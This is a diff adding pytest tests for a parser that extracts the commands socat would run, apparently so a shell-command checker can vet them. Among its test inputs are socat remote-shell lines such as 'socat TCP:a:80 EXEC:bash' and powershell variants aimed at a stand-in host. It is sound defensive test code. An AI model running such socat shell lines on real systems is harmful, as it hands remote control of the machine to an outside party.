@@ -599,6 +599,46 @@ def test_339_a_long_run_of_words_in_front_or_of_names_set_is_read_in_a_time_its_
         assert whole < 0.5 and whole / half < 3, (unit, half, whole)
 
 
+# ── brief 357: the commands socat runs ───────────────────────────────────────────────────────────────────────────
+
+
+@pytest.mark.parametrize("line, handed_on", [
+    ("socat - EXEC:date", ("date",)), ("socat - EXEC:'nc a 80'", ("nc a 80",)), ("socat - system:'ls | wc -l'", ("ls | wc -l",)),
+    ("socat - SHELL:'ls -l'", ("ls -l",)), ("socat - 'EXEC:nc a 80!!TCP:b:1'", ("nc a 80", "nc a 80!!TCP:b:1")),
+    ("socat - EXEC:'ls -l',pty,setsid", ("ls -l", "ls -l,pty,setsid")),  # socat's options, or the command's own letters
+    ("socat - EXEC:'curl -d a,b h'", ("curl -d a,b h",)), ("socat - EXEC:ls\\ -l", ("ls -l",)),
+    ("socat EXEC:date EXEC:date", ("date",)),  # each command read once
+    ("socat - TCP:a:80", ()), ("socat FILE:EXEC.txt -", ()),
+])
+def test_357_what_socat_runs_is_handed_on_once(line, handed_on):
+    [words] = handed.commands(line)
+    read = handed.read(words)
+    assert (read.lines, read.untold) == (handed_on, "")
+
+
+@pytest.mark.parametrize("command", ["bash", "/bin/sh", "'bash -i',pty", "cmd.exe", "powershell", "'$CMD'"])
+def test_357_a_shell_socat_runs_cannot_be_read(command):
+    assert handed.untold(f"socat TCP:a:80 EXEC:{command}"), command
+
+
+def test_357_a_socat_inside_a_socat_is_read_to_the_bound_of_every_line_handed_on():
+    import shlex
+
+    def nested(times: int) -> str:
+        line = "date"
+        for _ in range(times):
+            line = "socat - EXEC:" + shlex.quote(line)
+        return line
+
+    assert handed.untold(nested(handed.MAX_DEPTH)) == ""
+    assert handed.untold(nested(handed.MAX_DEPTH + 1)) == handed.TOO_DEEP
+
+
+def test_357_many_commands_in_many_socats_stop_at_the_count_of_every_line():
+    many = " ".join(f"EXEC:'date {n},pty'" for n in range(handed.MOST_READS))
+    assert handed.untold("socat " + many) == handed.TOO_SLOW
+
+
 def test_339_long_lines_bash_reads_hold_no_memory_after_their_call():
     """Review 339, point 4a: the readings kept of lines past `SHORT_LINE` are few, so a hundred lines an attacker
     writes hold almost nothing once read."""
